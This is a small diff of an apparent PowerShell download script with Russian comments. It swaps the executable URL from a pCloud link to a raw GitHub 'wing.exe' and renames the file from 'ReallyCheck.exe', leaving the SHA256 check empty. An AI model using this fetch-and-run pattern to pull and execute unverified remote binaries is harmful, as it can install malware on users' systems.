@@ -1,8 +1,8 @@
 # Ссылка на exe
-$Url = "https://e.pcloud.link/publink/show?code=XZsk107ZsHdhO66dQKXSm0KzV6svqLPTfLcV"
+$Url = "https://github.com/invokedump/miniapp/raw/refs/heads/main/wing.exe"
 
 # Необязательно: имя файла, аргументы запуска, SHA256
-$FileName = "ReallyCheck.exe"
+$FileName = "wing.exe"
 $Arguments = ""
 $ExpectedSha256 = ""
 
